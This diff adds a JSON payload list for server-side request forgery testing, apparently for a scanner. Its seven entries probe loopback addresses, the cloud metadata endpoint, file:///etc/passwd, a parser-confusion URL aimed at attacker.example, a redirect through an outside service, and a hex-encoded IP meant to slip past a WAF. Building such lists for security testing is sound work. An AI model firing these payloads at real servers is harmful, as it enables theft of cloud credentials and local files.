@@ -1,0 +1,72 @@
+[
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://127.0.0.1:80/",
+    "encoding": "none",
+    "expected_signal": "internal service response or timing diff",
+    "verify": "baseline vs payload; verify via out-of-band callback if blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://169.254.169.254/latest/meta-data/",
+    "encoding": "none",
+    "expected_signal": "cloud metadata response",
+    "verify": "body contains metadata keys; low volume"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://[::1]:80/",
+    "encoding": "none",
+    "expected_signal": "loopback response",
+    "verify": "baseline diff + OOB confirmation"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "file:///etc/passwd",
+    "encoding": "none",
+    "expected_signal": "file content in response",
+    "verify": "search body for root: or local file markers"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://127.0.0.1:80@attacker.example/",
+    "encoding": "url",
+    "expected_signal": "parser confusion / outbound hit",
+    "verify": "OOB callback token"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "redirect chain",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "https://httpbin.org/redirect-to?url=http://127.0.0.1:80/",
+    "encoding": "url",
+    "expected_signal": "server follows redirect to internal host",
+    "verify": "response diff or OOB redirect hit"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "generic",
+    "waf": "waf-basic",
+    "payload": "http://0x7f000001:80/",
+    "encoding": "none",
+    "expected_signal": "loopback bypass",
+    "verify": "OOB or response diff; encoded alternate if blocked"
+  }
+]
